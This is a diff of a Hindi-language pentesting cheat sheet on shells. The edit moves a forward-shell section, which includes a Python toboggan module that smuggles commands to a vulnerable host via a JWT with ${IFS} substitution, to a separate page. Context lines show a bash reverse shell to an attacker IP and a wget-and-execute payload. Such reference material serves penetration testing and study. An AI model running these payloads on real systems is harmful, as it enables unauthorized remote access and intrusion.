@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>फ़ॉरवर्ड शेल
-
-जब RCE उपलब्ध हो, लेकिन फ़ायरवॉल, NAT या आउटबाउंड फ़िल्टरिंग के कारण रिवर्स शेल अवरुद्ध हो, तो RCE चैनल पर फ़ॉरवर्ड शेल एक अर्ध-इंटरैक्टिव सत्र प्रदान कर सकता है।<sup>[[12]](#references)</sup>
-
-इस उद्देश्य के लिए सुझाया गया टूल [toboggan](https://github.com/n3rada/toboggan.git) है, जो कमांड-निष्पादन प्रिमिटिव को एक इंटरैक्टिव सत्र में लपेटता है।<sup>[[12]](#references)</sup>
-
-toboggan का उपयोग करने के लिए, अपने लक्ष्य सिस्टम के RCE संदर्भ के अनुरूप एक Python मॉड्यूल बनाएँ; इसके मॉड्यूल इंटरफ़ेस में `execute(command, timeout)` फ़ंक्शन अपेक्षित है, जो कमांड का आउटपुट लौटाता है।<sup>[[12]](#references)</sup> उदाहरण के लिए, `nix.py` नामक मॉड्यूल की संरचना इस प्रकार हो सकती है:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-toboggan के मौजूदा कमांड-लाइन फ़ॉर्म का उपयोग करके मॉड्यूल चलाएँ:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-इससे इंटरैक्टिव सत्र शुरू होता है। अंतर्निहित Burp Suite बैकएंड के लिए `toboggan --request burp_request.xml` का उपयोग करें; कमांड-रैपर बैकएंड के लिए `toboggan --exec-wrapper '<command_template>'` का उपयोग करें।<sup>[[12]](#references)</sup>
-
-एक अन्य विकल्प `IppSec` का फ़ॉरवर्ड-शेल कार्यान्वयन [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell) है।<sup>[[13]](#references)</sup>
-
-आपको निम्नलिखित हिस्सों में बदलाव करने होंगे:<sup>[[13]](#references)</sup>
-
-- कमज़ोर होस्ट का URL
-- आपके पेलोड का प्रीफ़िक्स और सफ़िक्स (यदि कोई हो)
-- पेलोड भेजने का तरीका (हेडर? डेटा? अतिरिक्त जानकारी?)
-
-फिर, आप **कमांड भेज** सकते हैं या पूरा PTY पाने के लिए **`upgrade` कमांड** का उपयोग कर सकते हैं; कार्यान्वयन लगभग 1.3 सेकंड के अंतराल पर आउटपुट की जाँच करता है।<sup>[[13]](#references)</sup>
+जब कोई मौजूदा RCE चैनल काम करता हो, लेकिन फ़ायरवॉल, NAT या आउटबाउंड फ़िल्टरिंग के कारण कनेक्ट-बैक शेल अवरुद्ध हो, तो इसके बजाय [RCE चैनल पर फ़ॉरवर्ड शेल](../forward-shells-over-rce.md) का उपयोग करें।
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash संदर्भ पुस्तिका: रीडायरेक्शन](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash संदर्भ पुस्तिका: Bash चलाना](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [ग्लोबल सॉकेट परिनियोजन निर्देश](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
